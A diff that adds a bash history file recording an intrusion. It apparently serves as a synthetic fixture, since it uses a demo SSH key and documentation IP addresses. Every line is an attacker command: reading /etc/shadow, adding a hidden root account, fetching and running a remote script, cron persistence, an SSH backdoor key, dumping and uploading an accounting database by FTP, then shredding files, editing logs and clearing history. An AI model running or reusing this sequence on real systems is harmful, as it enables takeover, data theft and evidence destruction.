@@ -1,0 +1,30 @@
+#1795833241
+id
+#1795833260
+cat /etc/shadow
+#1795833310
+useradd -o -u 0 -g 0 -M -d /var/lib/sysupdate -s /bin/bash sysupdate
+#1795833370
+passwd sysupdate
+#1795833480
+wget http://203.0.113.99/x.sh -O /tmp/.x.sh
+#1795833489
+chmod +x /tmp/.x.sh
+#1795833495
+/tmp/.x.sh
+#1795833602
+(crontab -l; echo "*/10 * * * * /tmp/.x.sh >/dev/null 2>&1") | crontab -
+#1795833690
+mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFakeSyntheticKeyForDemoOnly0000000000 op@kali' >> /root/.ssh/authorized_keys
+#1795833840
+pg_dump -U postgres accounting > /tmp/.cache/acc.sql
+#1795834050
+tar czf /tmp/.cache/db_backup.tgz /tmp/.cache/acc.sql /srv/accounting/contracts
+#1795834323
+curl -T /tmp/.cache/db_backup.tgz ftp://198.51.100.77/in/ --user drop:drop2026
+#1795834900
+shred -u /tmp/.cache/acc.sql /tmp/.cache/db_backup.tgz
+#1795834930
+sed -i '/203.0.113.45/d' /var/log/nginx/access.log.1
+#1795834980
+unset HISTFILE; history -c
